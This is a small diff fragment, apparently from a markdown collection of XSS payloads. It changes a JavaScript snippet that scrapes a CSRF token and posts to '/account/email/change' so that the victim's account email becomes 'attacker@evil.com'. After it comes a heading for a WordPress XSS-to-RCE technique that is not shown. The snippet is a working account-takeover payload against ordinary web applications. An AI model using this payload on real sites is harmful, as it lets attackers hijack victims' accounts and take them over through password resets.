@@ -311,7 +311,7 @@ var token = /csrf_token['":\s]+([^'"<\s]+)/.exec(r.responseText)[1];
 var f = new XMLHttpRequest();
 f.open('POST', '/account/email/change', true);
 f.setRequestHeader('Content-Type', 'application/x-www-form-urlencoded');
-f.send('email=<EMAIL-REDACTED>&csrf='+token);
+f.send('email=attacker@evil.com&csrf='+token);
 ```
 
 ### WordPress XSS → RCE (admin session + Hello Dolly plugin):
